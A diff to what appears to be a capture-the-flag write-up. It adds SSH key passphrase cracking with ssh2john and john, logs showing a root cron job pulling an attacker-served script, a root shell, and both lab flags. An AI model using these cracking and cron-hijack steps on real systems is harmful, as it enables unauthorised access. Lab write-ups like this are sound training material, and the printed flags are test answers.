@@ -38,7 +38,12 @@ Proc-Type: 4,ENCRYPTED
 DEK-Info: AES-128-CBC, 8F5D92F34F42626F13A7493AB48F337
 ...
 -----END RSA PRIVATE KEY-----
-Used the key to login via SSH as james and got user flag:
+The key was encrypted, so cracked its passphrase with ssh2john + john:
+
+ssh2john li.txt > ket.txt
+john --wordlist=/usr/share/wordlists/rockyou.txt ket.txt
+john --show ket.txt
+Then used the key + passphrase to login via SSH as james and got user flag:
 
 cat user.txt
 thm{65c1aaf000506e56996822c6281e6bf7}
@@ -69,12 +74,14 @@ Cron fetched the file every minute:
 10.114.164.142 - - [10/Dec/2026 12:58:01] "GET /downloads/src/buildscript.sh HTTP/1.1" 200 -
 10.114.164.142 - - [10/Dec/2026 12:59:01] "GET /downloads/src/buildscript.sh HTTP/1.1" 200 -
 10.114.164.142 - - [10/Dec/2026 13:00:02] "GET /downloads/src/buildscript.sh HTTP/1.1" 200 -
+
 Root
 id
 uid=0(root) gid=0(root) groups=0(root)
 
 cat /root/root.txt
 thm{7f336f8c359dbac18d54fdd64ea753bb}
+
 Risk
 Cron job running curl | bash as root with no integrity check.
 Internal hostname overpass.thm can be redirected via /etc/hosts.
